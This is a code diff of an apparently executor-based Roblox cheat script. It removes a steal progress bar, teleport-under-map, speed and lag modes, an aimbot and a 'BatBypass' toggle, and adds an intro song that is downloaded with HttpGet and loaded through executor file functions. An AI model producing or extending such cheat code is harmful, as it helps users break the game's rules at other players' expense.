-			status.Text=text
-			if text=="STOLEN!"or text=="MISSED"or text=="RETRY"then
-				flashColor,flashAt=color,clock
-				Steal.pct.TextSize=18
-				TweenService:Create(Steal.pct,TweenInfo.new(0.35,Enum.EasingStyle.Back,Enum.EasingDirection.Out),
-					{TextSize=15}):Play()
-			end
-		end
-		status.TextColor3=color
-		local ledLevel
-		if text=="SCANNING"then
-			ledLevel=0.45+0.55*(0.5+0.5*math.sin(clock*4))
-		elseif text=="GET CLOSE"then
-			ledLevel=(math.floor(clock*8)%2==0)and 1 or 0.25
-		elseif active then
-			ledLevel=1
-		else
-			ledLevel=0.35
-		end
-		led.BackgroundColor3=color
-		led.BackgroundTransparency=1-ledLevel
-		ledHalo.Color=color
-		ledHalo.Transparency=1-ledLevel*0.4
-		local spin=busy and 240 or(active and 70 or 20)
-		edgeGrad.Rotation=(edgeGrad.Rotation+dt*spin)%360
-		edge.Transparency=active and 0.05 or 0.45
-		shineGrad.Offset=Vector2.new(((clock*(busy and 1.5 or 0.6))%2)-1,0)
-		fillGrad.Offset=Vector2.new(math.sin(clock*2.2)*0.12,0)
-		scan.Position=UDim2.new(0,14,(clock*0.35)%1.2-0.15,0)
-		local flashAge=clock-flashAt
-		if flashColor and flashAge<0.7 then
-			glow.BackgroundColor3=flashColor
-			glow.BackgroundTransparency=0.5+0.4*(flashAge/0.7)
-			trackStroke.Color=flashColor
-		else
-			glow.BackgroundColor3=SHADOW
-			glow.BackgroundTransparency=busy and(0.5+0.08*math.sin(clock*10))or(active and 0.6 or 0.75)
-			trackStroke.Color=TRACK_EDGE
-		end
-		local distText=distance and string.format("%.1f st",distance)or""
-		if distText~=lastDist then
-			lastDist=distText
-			distLbl.Text=distText
-		end
-		distLbl.TextColor3=text=="GET CLOSE"and TONE.approach or MUTED
-	end)
-	local dragInput,dragStart,startPos,startAbs=nil,nil,nil,nil
-	pbFrame.InputBegan:Connect(function(input)
-		local kind=input.UserInputType
-		if dragInput and dragInput.UserInputState~=Enum.UserInputState.Begin
-			and dragInput.UserInputState~=Enum.UserInputState.Change then
-			dragInput=nil
-		end
-		if dragInput or State.uiLocked or(kind~=Enum.UserInputType.MouseButton1 and kind~=Enum.UserInputType.Touch)then
-			return
-		end
-		dragInput,dragStart,startPos,startAbs=input,input.Position,pbFrame.Position,pbFrame.AbsolutePosition
-	end)
-	UIS.InputChanged:Connect(function(input)
-		if not dragInput or not pbFrame.Parent then
-			return
-		end
-		local follows=input==dragInput
-			or(dragInput.UserInputType==Enum.UserInputType.MouseButton1
-				and input.UserInputType==Enum.UserInputType.MouseMovement)
-		if not follows then
-			return
-		end
-		local d=input.Position-dragStart
-		local dx,dy=d.X,d.Y
-		local origin,area=Positions.screenArea(pbFrame)
-		if origin then
-			local size=pbFrame.AbsoluteSize
-			dx=math.clamp(startAbs.X+dx,origin.X,origin.X+math.max(0,area.X-size.X))-startAbs.X
-			dy=math.clamp(startAbs.Y+dy,origin.Y,origin.Y+math.max(0,area.Y-size.Y))-startAbs.Y
-		end
-		pbFrame.Position=UDim2.new(startPos.X.Scale,startPos.X.Offset+dx,startPos.Y.Scale,startPos.Y.Offset+dy)
-	end)
-	UIS.InputEnded:Connect(function(input)
-		if not dragInput then
-			return
-		end
-		local ended=input==dragInput
-			or(dragInput.UserInputType==Enum.UserInputType.MouseButton1
-				and input.UserInputType==Enum.UserInputType.MouseButton1)
-		if ended then
-			dragInput=nil
-			if pbFrame.Parent then
-				Positions.savePanel()
-				Positions.saveStealBar()
-			end
-		end
-	end)
-	task.spawn(function()
-		for _=1,20 do
-			local root=pbFrame.Parent
-			if not root then
-				return
-			end
-			if root.ClassName~="ScreenGui"or root.AbsoluteSize.X>1 then
-				break
-			end
-			task.wait(0.1)
-		end
-		Positions.fitStealBar()
-	end)
-end
+
 task.spawn(function()
-	task.wait(0.1)
-	createProgressBar()
+    local function CleanHubCustomAsset(CleanHubFile)
+        for _,CleanHubAssetFunction in ipairs({getcustomasset,getsynasset,getasset}) do
+            if typeof(CleanHubAssetFunction)=="function" then
+                local CleanHubOk,CleanHubAsset=pcall(function() return CleanHubAssetFunction(CleanHubFile) end)
+                if CleanHubOk and type(CleanHubAsset)=="string" and CleanHubAsset~="" then return CleanHubAsset end
+            end
+        end
+        return nil
+    end
+    local CleanHubAsset=CleanHubCustomAsset(CleanHubSongFile)
+    if not CleanHubAsset and isfile and isfile(CleanHubSongFile) then CleanHubAsset=CleanHubCustomAsset(CleanHubSongFile) end
+    if not CleanHubAsset and writefile then
+        local CleanHubOk,CleanHubData=pcall(function() return game:HttpGet(CleanHubSongUrl) end)
+        if CleanHubOk and type(CleanHubData)=="string" and #CleanHubData>100 and pcall(function() writefile(CleanHubSongFile,CleanHubData) end) then
+            CleanHubAsset=CleanHubCustomAsset(CleanHubSongFile)
+        end
+    end
+    if CleanHubFinished or not CleanHubAsset then return end
+    CleanHubIntroSound=Instance.new("Sound")
+    CleanHubIntroSound.Name="CleanIntroSong"; CleanHubIntroSound.SoundId=CleanHubAsset; CleanHubIntroSound.Volume=1; CleanHubIntroSound.Looped=false
+    CleanHubIntroSound.Parent=game:GetService("SoundService")
+    CleanHubSoundEndedConnection=CleanHubIntroSound.Ended:Connect(CleanHubFinish)
+    pcall(function() CleanHubIntroSound:Play() end)
 end)
-task.spawn(function()
-	local now=tick()
-	local frameRateSamples={}
-	local frameRate=60
-	RunService.RenderStepped:Connect(function()
-		local now2=tick()
-		local delta=now2-now
-		now=now2
-		if delta>0 then
-			table.insert(frameRateSamples,1/delta)
-			if#frameRateSamples>30 then
-				table.remove(frameRateSamples,1)
-			end
-			local sum=0
-			for _,v in ipairs(frameRateSamples)do
-				sum+=v
-			end
-			frameRate=sum/#frameRateSamples
-		end
-	end)
-	local function radiusText(radius)
-		if type(radius)~="number"then
-			return"--"
-		end
-		if math.abs(radius-math.floor(radius+0.5))<0.05 then
-			return tostring(math.floor(radius+0.5))
-		end
-		return string.format("%.1f",radius)
-	end
-	while true do
-		local pingMs=0
-		pcall(function()
-			pingMs=LP:GetNetworkPing()*1000
-		end)
-		if Steal.info then
-			local radius=Steal.activeRadius and Steal.activeRadius()or Steal.settings.StealRadius
-			Steal.info.Text=string.format(
-				"%d FPS · %d MS · R %s",
-				math.floor(frameRate+0.5),
-				math.floor(pingMs+0.5),
-				radiusText(radius)
-			)
-		end
-		task.wait(0.5)
-	end
-end)
-local function teleportBelowMap(force)
-	local char=LP.Character
-	if not char then
-		return
-	end
-	local root=char:FindFirstChild("HumanoidRootPart")
-	if not root then
-		return
-	end
-	local hum=char:FindFirstChildOfClass("Humanoid")
-	if not hum then
-		return
-	end
-	if not force then
-		if hum.FloorMaterial~=Enum.Material.Air then
-			return
-		end
-		if root.Position.Y<State.autoTpDownHeight then
-			return
-		end
-	end
-	root.CFrame=CFrame.new(root.Position.X,-7,root.Position.Z)*CFrame.Angles(0,select(2,root.CFrame:ToEulerAnglesYXZ()),0)
-	root.AssemblyLinearVelocity=Vector3.zero
+
+local CleanHubSkip=Instance.new("TextButton",CleanHubGui)
+CleanHubSkip.Size=UDim2.fromScale(1,1)
+CleanHubSkip.BackgroundTransparency=1
+CleanHubSkip.Text=""
+CleanHubSkip.BorderSizePixel=0
+CleanHubSkip.AutoButtonColor=false
+CleanHubSkip.ZIndex=10
+CleanHubSkip.Activated:Connect(CleanHubFinish)
+
+task.delay(10, CleanHubFinish)
+
+while not CleanHubFinished do
+    task.wait(0.05)
 end
-TpDown.now=function()
-	pcall(teleportBelowMap,true)
-end
-TpDown.startAuto=function()
-	if Conns.autoTpDown then
-		return
-	end
-	Conns.autoTpDown=RunService.Heartbeat:Connect(function()
-		if not State.autoTpDownEnabled then
-			return
-		end
-		pcall(teleportBelowMap,false)
-	end)
-end
-TpDown.stopAuto=function()
-	if Conns.autoTpDown then
-		Conns.autoTpDown:Disconnect()
-		Conns.autoTpDown=nil
-	end
-end
-function Speed.getActive()
-	return State.laggerCarryEnabled and State.laggerCarrySpeed
-		or State.laggerEnabled and State.laggerSpeed
-		or State.speedToggled and State.carrySpeed
-		or State.normalSpeed
-end
-function Speed.refreshLabel()
-	local lagOn=State.laggerEnabled or State.laggerCarryEnabled
-	local lagSub=State.laggerCarryEnabled and"Carry"or(State.laggerEnabled and"Normal"or"")
-	local carrySub=""
-	if not lagOn then
-		carrySub=State.speedToggled and"Carry"or"Normal"
-	end
-	if Speed.carryRow then
-		Speed.carryRow(State.speedToggled==true,carrySub)
-	end
-	if Speed.lagRow then
-		Speed.lagRow(lagOn,lagSub)
-	end
-end
-function Speed.set(carry,lagNormal,lagCarry)
-	State.speedToggled=carry
-	State.laggerEnabled=lagNormal
-	State.laggerCarryEnabled=lagCarry
-	if lagCarry then
-		if State.autoLeftEnabled then
-			State.autoLeftEnabled=false
-			AutoPlay.stopLeft()
-			if UI.stack.autoLeft then
-				UI.stack.autoLeft.setOn(false)
-			end
-		end
-		if State.autoRightEnabled then
-			State.autoRightEnabled=false
-			AutoPlay.stopRight()
-			if UI.stack.autoRight then
-				UI.stack.autoRight.setOn(false)
-			end
-		end
-		if State.batAimbotToggled then
-			State.batAimbotToggled=false
-			Aimbot.stop()
-			if UI.stack.aimbot then
-				UI.stack.aimbot.setOn(false)
-			end
-		end
-		if BatBypass.engineOn and BatBypass.stop then
-			BatBypass.stop()
-		end
-	end
-	if UI.stack.carrySpeed then
-		UI.stack.carrySpeed.setOn(carry)
-	end
-	if UI.stack.lagger then
-		UI.stack.lagger.setOn(lagNormal)
-	end
-	if UI.stack.lagguerSpeed then
-		UI.stack.lagguerSpeed.setOn(lagCarry)
-	end
-	Speed.refreshLabel()
-	Config.request()
-end
-function Speed.toggleCarry()
-	if State.laggerEnabled or State.laggerCarryEnabled then
-		Speed.set(true,false,false)
-	else
-		Speed.set(not State.speedToggled,false,false)
-	end
-end
-function Speed.cycleLagger()
-	if not(State.laggerEnabled or State.laggerCarryEnabled)then
-		Speed.set(false,false,true)
-	elseif State.laggerCarryEnabled then
-		Speed.set(false,true,false)
-	else
-		Speed.set(false,false,true)
-	end
-end
-Speed.refreshLabel()
--- Auto Carry: turns Carry Mode on while holding a brainrot and off when it is dropped
-AutoCarry.active=false
-function AutoCarry.holding()
-	return LP:GetAttribute("Stealing")==true
-end
-function AutoCarry.update()
-	if AutoCarry.holding()then
-		if not State.autoCarryEnabled then
-			return
-		end
-		-- lagger modes have their own carry speed: leave them alone
-		if State.laggerEnabled or State.laggerCarryEnabled then
-			return
-		end
-		if not State.speedToggled then
-			AutoCarry.active=true
-			Speed.set(true,false,false)
-		end
-	elseif AutoCarry.active then
-		AutoCarry.active=false
-		if State.speedToggled and not(State.laggerEnabled or State.laggerCarryEnabled)then
-			Speed.set(false,false,false)
-		end
-	end
-end
-function AutoCarry.setEnabled(on)
-	State.autoCarryEnabled=on==true
-	if UI.toggles.autoCarry then
-		UI.toggles.autoCarry(State.autoCarryEnabled)
-	end
-	if State.autoCarryEnabled then
-		AutoCarry.update()
-	end
-end
-LP:GetAttributeChangedSignal("Stealing"):Connect(function()
-	pcall(AutoCarry.update)
-end)
-mobilePanel=Instance.new("Frame",floatingGui)
-mobilePanel.Name="MobilePanel"
-mobilePanel.Size=UDim2.new(0,PANEL_W,0,PANEL_H)
-mobilePanel.BackgroundTransparency=1
-mobilePanel.BorderSizePixel=0
-mobilePanel.ZIndex=15
-local panelDragMoved=false
-local panelDrag=nil
-local btnDrag=nil
-local STACK_GRAD_OFF=ColorSequence.new({
-	ColorSequenceKeypoint.new(0.00,Color3.fromRGB(60,8,14)),
-	ColorSequenceKeypoint.new(0.35,Color3.fromRGB(24,4,7)),
-	ColorSequenceKeypoint.new(0.70,Color3.fromRGB(10,2,4)),
-	ColorSequenceKeypoint.new(1.00,Color3.fromRGB(0,0,0)),
-})
-local STACK_GRAD_ON=ColorSequence.new({
-	ColorSequenceKeypoint.new(0.00,Color3.fromRGB(255,80,95)),
-	ColorSequenceKeypoint.new(0.35,Color3.fromRGB(240,34,52)),
-	ColorSequenceKeypoint.new(0.70,Color3.fromRGB(200,16,34)),
-	ColorSequenceKeypoint.new(1.00,Color3.fromRGB(140,0,18)),
-})
-local function paintStackBtn(grad,label,stroke,on,image)
-	grad.Color=Theme.seq(on and STACK_GRAD_ON or STACK_GRAD_OFF)
-	image.ImageTransparency=on and 0.7 or MENU_BG_T
-	label.TextColor3=WHITE_PURE
-	stroke.Color=on and Theme.c(255,170,178)or C.rowBorder
-	stroke.Thickness=on and 1.8 or 1
-	stroke.Transparency=on and 0.05 or 0.45
-end
-for i,def in ipairs(stackDefs)do
-	local btnFrame=Instance.new("Frame",mobilePanel)
-	btnFrame.Name="StackBtn_"..def.key
-	btnFrame.Size=UDim2.new(0,BTN_W,0,BTN_H)
-	local defaultX=((i-1)%COLS)*(BTN_W+BTN_GAP)
-	local defaultY=math.floor((i-1)/COLS)*(BTN_H+BTN_GAP+10)
-	local savedBtn=State.buttonPositions[def.key]
-	local btnX=type(savedBtn)=="table"and tonumber(savedBtn.x)or defaultX
-	local btnY=type(savedBtn)=="table"and tonumber(savedBtn.y)or defaultY
-	btnFrame.Position=UDim2.new(0,btnX,0,btnY)
-	btnFrame.BackgroundColor3=WHITE_PURE
-	btnFrame.BorderSizePixel=0
-	btnFrame.ZIndex=16
-	mkCorner(btnFrame,14)
-	btnFrame.ClipsDescendants=true
-	local btnStroke=mkStroke(btnFrame,C.rowBorder,1)
-	local btnGrad=Instance.new("UIGradient",btnFrame)
-	btnGrad.Rotation=90
-	local tileMask=Instance.new("CanvasGroup",btnFrame)
-	tileMask.Name="MenuImageMask"
-	tileMask.Size=UDim2.new(1,0,1,0)
-	tileMask.BackgroundTransparency=1
-	tileMask.BorderSizePixel=0
-	tileMask.ClipsDescendants=true
-	tileMask.ZIndex=16
-	mkCorner(tileMask,14)
-	local tileImg=Instance.new("ImageLabel",tileMask)
-	tileImg.Name="MenuImageBackground"
-	tileImg.Size=UDim2.new(0,PANEL_W,0,PANEL_H)
-	tileImg.Position=UDim2.new(0,-defaultX,0,-defaultY)
-	tileImg.BackgroundTransparency=1
-	tileImg.BorderSizePixel=0
-	tileImg.ScaleType=Enum.ScaleType.Crop
-	tileImg.ImageTransparency=MENU_BG_T
-	tileImg.Image=Theme.bg()
-	tileImg.ZIndex=16
-	local nl=Instance.new("TextLabel",btnFrame)
-	nl.Size=UDim2.new(1,0,1,0)
-	nl.Position=UDim2.new(0,0,0,0)
-	nl.BackgroundTransparency=1
-	nl.Text=def.label
-	pcall(function()
-		nl.AutoLocalize=false
-	end)
-	nl.TextColor3=WHITE_PURE
-	nl.Font=Enum.Font.GothamBlack
-	nl.TextSize=10
-	nl.TextWrapped=true
-	nl.TextXAlignment=Enum.TextXAlignment.Center
-	nl.ZIndex=17
-	local btnState=false
-	paintStackBtn(btnGrad,nl,btnStroke,false,tileImg)
-	local function setOn(on)
-		btnState=on
-		paintStackBtn(btnGrad,nl,btnStroke,on,tileImg)
-		if UI.menuToggles[def.key]then
-			UI.menuToggles[def.key](on)
-		end
-	end
-	UI.stack[def.key]={
-		setOn=setOn,isOn=function()
-			return btnState
-		end,image=tileImg,
-		frame=btnFrame,key=def.key,defaultPos=UDim2.new(0,defaultX,0,defaultY),baseX=defaultX,baseY=defaultY,
-	}
-	local function onTap()
-		if State.editMode or panelDragMoved then
-			return
-		end
-		if def.key=="tpDown"then
-			TpDown.now()
-			UI.stack.tpDown.flash()
-			return
-		end
-		if def.key=="drop"then
-			Drop.run()
-			return
-		end
-		if def.key=="aimbot"then
-			local newState=not btnState
-			setOn(newState)
-			State.batAimbotToggled=newState
-			if newState then
-				if State.autoLeftEnabled then
-					State.autoLeftEnabled=false
-					AutoPlay.stopLeft()
-					if UI.stack.autoLeft then
-						UI.stack.autoLeft.setOn(false)
-					end
-				end
-				if State.autoRightEnabled then
-					State.autoRightEnabled=false
-					AutoPlay.stopRight()
-					if UI.stack.autoRight then
-						UI.stack.autoRight.setOn(false)
-					end
-				end
-				pcall(Aimbot.start)
-			else
-				Aimbot.stop()
-			end
-			Config.request()
-			return
-		end
-		if def.key=="lagguerSpeed"then
-			Speed.set(false,false,not btnState)
-			return
-		end
-		if def.key=="batBypass"then
-			BatBypass.toggle()
-			return
-		end
-		if def.key=="autoLeft"then
-			local newState=not btnState
-			if newState then
-				AutoPlay.disableRight()
-			end
-			State.autoLeftEnabled=newState
-			setOn(newState)
-			if UI.toggles.autoLeft then
-				UI.toggles.autoLeft(newState)
-			end
-			if newState then
-				AutoPlay.startLeft()
-			else
-				AutoPlay.stopLeft()
-			end
-			Config.request()
-			return
-		end
-		if def.key=="autoRight"then
-			local newState=not btnState
-			if newState then
-				AutoPlay.disableLeft()
-			end
-			State.autoRightEnabled=newState
-			setOn(newState)
-			if UI.toggles.autoRight then
-				UI.toggles.autoRight(newState)
-			end
-			if newState then
-				AutoPlay.startRight()
-			else
-				AutoPlay.stopRight()
-			end
-			Config.request()
-			return
-		end
-		if def.key=="carrySpeed"then
-			Speed.set(not btnState,false,false)
-			return
-		end
-		if def.key=="lagger"then
-			Speed.set(false,not btnState,false)
-			return
-		end
-	end
-	local clickArea=Instance.new("TextButton",btnFrame)
-	clickArea.Size=UDim2.new(1,0,1,0)
-	clickArea.BackgroundTransparency=1
-	clickArea.Text=""
-	clickArea.ZIndex=18
-	clickArea.AutoButtonColor=false
-	UI.stack[def.key].tap=onTap
-	local flashToken=0
-	UI.stack[def.key].flash=function()
-		flashToken+=1
-		local token=flashToken
-		setOn(true)
-		task.delay(0.3,function()
-			if token==flashToken then
-				setOn(false)
-			end
-		end)
-	end
-	clickArea.MouseButton1Click:Connect(onTap)
-	clickArea.MouseButton2Click:Connect(onTap)
-	clickArea.InputBegan:Connect(function(inp)
-		if inp.UserInputType~=Enum.UserInputType.MouseButton1 and inp.UserInputType~=Enum.UserInputType.Touch then
-			return
-		end
-		panelDragMoved=false
-		if State.uiLocked then
-			return
-		end
-		if State.editMode then
-			btnDrag={frame=btnFrame,img=tileImg,key=def.key,start=inp.Position,pos=btnFrame.Position}
-		else
-			panelDrag={start=inp.Position,pos=mobilePanel.Position}
-		end
-		inp.Changed:Connect(function()
-			if inp.UserInputState~=Enum.UserInputState.End then
-				return
-			end
-			if btnDrag and btnDrag.key==def.key then
-				if panelDragMoved then
-					local sc=math.max(buttonScalePercent/100,0.01)
-					State.buttonPositions[def.key]={x=btnFrame.Position.X.Offset/sc,y=btnFrame.Position.Y.Offset/sc}
-					task.spawn(Positions.savePanel)
-				end
-				btnDrag=nil
-			end
-			if panelDrag then
-				panelDrag=nil
-				if panelDragMoved then
-					task.spawn(Positions.savePanel)
-				end
-			end
-		end)
-	end)
-end
-UIS.InputChanged:Connect(function(inp)
-	if inp.UserInputType~=Enum.UserInputType.MouseMovement and inp.UserInputType~=Enum.UserInputType.Touch then
-		return
-	end
-	if State.uiLocked then
-		return
-	end
-	if btnDrag then
-		local delta=inp.Position-btnDrag.start
-		if not panelDragMoved and delta.Magnitude<4 then
-			return
-		end
-		panelDragMoved=true
-		local p=btnDrag.pos
-		btnDrag.frame.Position=UDim2.new(0,p.X.Offset+delta.X,0,p.Y.Offset+delta.Y)
-		return
-	end
-	if not panelDrag then
-		return
-	end
-	local delta=inp.Position-panelDrag.start
-	if not panelDragMoved and delta.Magnitude<5 then
-		return
-	end
-	panelDragMoved=true
-	local p=panelDrag.pos
-	mobilePanel.Position=UDim2.new(p.X.Scale,p.X.Offset+delta.X,p.Y.Scale,p.Y.Offset+delta.Y)
-end)
-makeDraggable(mobilePanel)
-if hasSavedPanel and Positions.panel
-	and type(Positions.panel.XScale)=="number"and type(Positions.panel.XOffset)=="number"
-	and type(Positions.panel.YScale)=="number"and type(Positions.panel.YOffset)=="number"then
-	mobilePanel.Position=UDim2.new(Positions.panel.XScale,Positions.panel.XOffset,
-		Positions.panel.YScale,Positions.panel.YOffset)
-else
-	mobilePanel.Position=DEFAULT_PANEL_POS
-end
+
+task.wait(0.4)
+
+-- ============================================================
+-- FIN INTRO
+-- ============================================================
+
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local UIS = game:GetService("UserInputService")
+local TS = game:GetService("TweenService")
+local Lighting = game:GetService("Lighting")
+local HS = game:GetService("HttpService")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local Workspace = game:GetService("Workspace")
+local LP = Players.LocalPlayer
+local camera = workspace.CurrentCamera
+
+local _tick          = tick
+local _clamp         = math.clamp
+local _floor         = math.floor
+local _abs           = math.abs
+local _huge          = math.huge
+local _sqrt          = math.sqrt
+local _V3new         = Vector3.new
+local _V3zero        = Vector3.zero
+local _CFnew         = CFrame.new
+local _CFlookAt      = CFrame.lookAt
+local _RayParams_new = RaycastParams.new
+
+local _GetPlayersCached
 do
-	-- ============================================================
-	-- MODO NAVIDAD · izquierda rojo / derecha verde + luces de navidad
-	-- ============================================================
-	local XMAS_RED=Color3.fromRGB(235,30,45)
-	local XMAS_GREEN=Color3.fromRGB(30,200,80)
-	local XMAS_GOLD=Color3.fromRGB(255,210,70)
-	local LIGHT_COLORS={
-		Color3.fromRGB(255,45,60),
-		Color3.fromRGB(40,230,90),
-		Color3.fromRGB(255,210,60),
-		Color3.fromRGB(70,150,255),
-		Color3.fromRGB(255,140,40),
-	}
-	local bulbs={}
-	local lightSets={}
-	local watchConns={}
-	local saved={}
-	local written={}
-	local edgeOriginal=nil
-	local function shiftColor(c)
-		local h,s,v=c:ToHSV()
-		if s<0.07 then
-			return c
-		end
-		local d=(h-0.985+0.5)%1-0.5
-		if math.abs(d)>=0.09 then
-			return c
-		end
-		return Color3.fromHSV((0.36+d)%1,s,v)
-	end
-	local function shiftSeq(seq)
-		local changed=false
-		local keys={}
-		for i,p in ipairs(seq.Keypoints)do
-			local c=shiftColor(p.Value)
-			if c~=p.Value then
-				changed=true
-			end
-			keys[i]=ColorSequenceKeypoint.new(p.Time,c)
-		end
-		return changed and ColorSequence.new(keys)or nil
-	end
-	local function sameValue(a,b)
-		if typeof(a)~=typeof(b)then
-			return false
-		end
-		if typeof(a)=="ColorSequence"then
-			local ka,kb=a.Keypoints,b.Keypoints
-			if #ka~=#kb then
-				return false
-			end
-			for i=1,#ka do
-				if ka[i].Time~=kb[i].Time or ka[i].Value~=kb[i].Value then
-					return false
-				end
-			end
-			return true
-		end
-		return a==b
-	end
-	local function isLight(obj)
-		local o=obj
-		for _=1,4 do
-			if not o then
-				return false
-			end
-			if o:GetAttribute("XmasLight")then
-				return true
-			end
-			o=o.Parent
-		end
-		return false
-	end
-	local function propsOf(obj)
-		if obj:IsA("UIStroke")or obj:IsA("UIGradient")then
-			return{"Color"}
-		end
-		if obj:IsA("TextLabel")or obj:IsA("TextButton")or obj:IsA("TextBox")then
-			return{"BackgroundColor3","TextColor3","TextStrokeColor3"}
-		end
-		if obj:IsA("ImageLabel")or obj:IsA("ImageButton")then
-			return{"BackgroundColor3","ImageColor3"}
-		end
-		if obj:IsA("GuiObject")then
-			return{"BackgroundColor3"}
-		end
-		return nil
-	end
-	local function processProp(obj,prop)
-		local ok,value=pcall(function()
-			return obj[prop]
-		end)
-		if not ok or value==nil then
-			return
-		end
-		local green
-		if typeof(value)=="ColorSequence"then
-			green=shiftSeq(value)
-		elseif typeof(value)=="Color3"then
-			local c=shiftColor(value)
-			if c~=value then
-				green=c
-			end
-		else
-			return
-		end
-		saved[obj]=saved[obj]or{}
-		written[obj]=written[obj]or{}
-		if green then
-			saved[obj][prop]=value
-			written[obj][prop]=green
-			pcall(function()
-				obj[prop]=green
-			end)
-		else
-			local w=written[obj][prop]
-			if w==nil or not sameValue(value,w)then
-				saved[obj][prop]=nil
-				written[obj][prop]=nil
-			end
-		end
-	end
-	local function watch(obj)
-		if isLight(obj)then
-			return
-		end
-		local props=propsOf(obj)
-		if not props then
-			return
-		end
-		for _,prop in ipairs(props)do
-			processProp(obj,prop)
-			local ok,sig=pcall(function()
-				return obj:GetPropertyChangedSignal(prop)
-			end)
-			if ok and sig then
-				table.insert(watchConns,sig:Connect(function()
-					if Xmas.on then
-						processProp(obj,prop)
-					end
-				end))
-			end
-		end
-	end
-	local function watchRoot(root)
-		if not root then
-			return
-		end
-		watch(root)
-		for _,d in ipairs(root:GetDescendants())do
-			watch(d)
-		end
-		table.insert(watchConns,root.DescendantAdded:Connect(function(d)
-			task.defer(function()
-				if Xmas.on and d.Parent then
-					watch(d)
-				end
-			end)
-		end))
-	end
-	local function unwatchAll()
-		for _,c in ipairs(watchConns)do
-			pcall(function()
-				c:Disconnect()
-			end)
-		end
-		watchConns={}
-		for obj,props in pairs(saved)do
-			for prop,red in pairs(props)do
-				local w=written[obj]and written[obj][prop]
-				pcall(function()
-					if w==nil or sameValue(obj[prop],w)then
-						obj[prop]=red
-					end
-				end)
-			end
-		end
-		saved={}
-		written={}
-	end
-	local function paintBulb(b,step)
-		local col=LIGHT_COLORS[(b.idx+math.floor(step/3))%#LIGHT_COLORS+1]
-		local lit=(b.idx+step)%2==0
-		b.f.BackgroundColor3=col
-		b.st.Color=col
-		b.f.BackgroundTransparency=lit and 0 or 0.45
-		b.st.Transparency=lit and 0.2 or 0.85
-	end
-	local function makeLights(parent,opts)
-		if not parent then
-			return nil
-		end
-		local holder=Instance.new("Frame")
-		holder.Name="XmasLights"
-		holder:SetAttribute("XmasLight",true)
-		holder.BackgroundTransparency=1
-		holder.BorderSizePixel=0
-		holder.AnchorPoint=Vector2.new(0.5,0)
-		holder.Position=opts.pos or UDim2.new(0.5,0,0,0)
-		holder.Size=opts.size or UDim2.new(1,-8,0,12)
-		holder.ZIndex=opts.z or 17
-		holder.Active=false
-		local wireY=opts.wireY or 2
-		local wire=Instance.new("Frame",holder)
-		wire.Name="Wire"
-		wire:SetAttribute("XmasLight",true)
-		wire.BackgroundColor3=Color3.fromRGB(25,70,30)
-		wire.BackgroundTransparency=0.1
-		wire.BorderSizePixel=0
-		wire.Size=UDim2.new(1,0,0,1)
-		wire.Position=UDim2.new(0,0,0,wireY)
-		wire.ZIndex=holder.ZIndex
-		local n=opts.count or 5
-		local bs=opts.bulb or 6
-		for i=1,n do
-			local frac=(i-0.5)/n
-			local b=Instance.new("Frame",holder)
-			b.Name="Bulb"
-			b:SetAttribute("XmasLight",true)
-			b.AnchorPoint=Vector2.new(0.5,0)
-			b.Position=UDim2.new(frac,0,0,wireY+(i%2==0 and 2 or 0))
-			b.Size=UDim2.fromOffset(bs,math.floor(bs*1.35+0.5))
-			b.BorderSizePixel=0
-			b.ZIndex=holder.ZIndex+1
-			Instance.new("UICorner",b).CornerRadius=UDim.new(1,0)
-			local st=Instance.new("UIStroke",b)
-			st:SetAttribute("XmasLight",true)
-			st.Thickness=1.6
-			local cap=Instance.new("Frame",b)
-			cap:SetAttribute("XmasLight",true)
-			cap.AnchorPoint=Vector2.new(0.5,1)
-			cap.Position=UDim2.new(0.5,0,0,1)
-			cap.Size=UDim2.new(0.7,0,0,2)
-			cap.BackgroundColor3=Color3.fromRGB(45,45,45)
-			cap.BorderSizePixel=0
-			cap.ZIndex=b.ZIndex+1
-			local bulb={f=b,st=st,idx=#bulbs+i}
-			paintBulb(bulb,0)
-			bulbs[#bulbs+1]=bulb
-		end
-		holder.Parent=parent
-		lightSets[#lightSets+1]=holder
-		return holder
-	end
-	task.spawn(function()
-		local step=0
-		while true do
-			task.wait(0.45)
-			if Xmas.on and #bulbs>0 then
-				step=step+1
-				for i=#bulbs,1,-1 do
-					local b=bulbs[i]
-					if not b.f.Parent then
-						table.remove(bulbs,i)
-					else
-						pcall(paintBulb,b,step)
-					end
-				end
-			end
-		end
-	end)
-	function Xmas.apply()
-		if Xmas.on then
-			return
-		end
-		Xmas.on=true
-		if mainEdgeGrad then
-			edgeOriginal=mainEdgeGrad.Color
-			mainEdgeGrad.Color=ColorSequence.new({
-				ColorSequenceKeypoint.new(0,XMAS_RED),
-				ColorSequenceKeypoint.new(0.25,Color3.fromRGB(255,255,255)),
-				ColorSequenceKeypoint.new(0.5,XMAS_GREEN),
-				ColorSequenceKeypoint.new(0.75,XMAS_GOLD),
-				ColorSequenceKeypoint.new(1,XMAS_RED),
-			})
-		end
-		-- derecha verde: columna derecha del menu y botones flotantes de la derecha
-		pcall(watchRoot,rightCol)
-		for _,ref in pairs(UI.stack)do
-			if ref.frame and(ref.baseX or 0)>0 then
-				pcall(watchRoot,ref.frame)
-			end
-		end
-		-- luces de navidad
-		for _,ref in pairs(UI.stack)do
-			if ref.frame then
-				pcall(makeLights,ref.frame,{count=5,bulb=6,z=17,size=UDim2.new(1,-10,0,12),pos=UDim2.new(0.5,0,0,1),wireY=2})
-			end
-		end
-		if Steal.frame then
-			pcall(makeLights,Steal.frame,{count=14,bulb=7,z=60,size=UDim2.new(1,-28,0,14),pos=UDim2.new(0.5,0,0,-4),wireY=2})
-		end
-		if mainOuter then
-			pcall(makeLights,mainOuter,{count=16,bulb=5,z=9,size=UDim2.new(1,-24,0,10),pos=UDim2.new(0.5,0,0,0),wireY=1})
-		end
-	end
-	function Xmas.remove()
-		if not Xmas.on then
-			return
-		end
-		Xmas.on=false
-		unwatchAll()
-		for _,h in ipairs(lightSets)do
-			pcall(function()
-				h:Destroy()
-			end)
-		end
-		lightSets={}
-		bulbs={}
-		if mainEdgeGrad and edgeOriginal then
-			mainEdgeGrad.Color=edgeOriginal
-		end
-		edgeOriginal=nil
-	end
-	if Theme.list[Theme.i]and Theme.list[Theme.i].xmas then
-		Xmas.apply()
-	end
+    local cache, cacheTime = nil, 0
+    _GetPlayersCached = function()
+        local now = _tick()
+        if cache and now - cacheTime < 0.03 then return cache end
+        cache = Players:GetPlayers()
+        cacheTime = now
+        return cache
+    end
 end
-local DROP_ASCEND_DURATION=0.2
